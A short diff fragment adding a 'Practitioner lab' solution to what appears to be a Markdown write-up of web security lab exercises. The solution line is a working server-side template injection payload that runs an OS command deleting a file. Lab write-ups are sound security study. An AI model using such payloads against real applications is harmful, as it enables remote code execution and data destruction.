@@ -16,3 +16,16 @@
         ```
 
 </details>
+
+<details>
+<summary>
+
+### Practitioner [lab]():<br>
+
+</summary>
+
+- Solution
+
+    1. {{__import__('os').popen('rm morale.txt').read()}}
+
+</details>
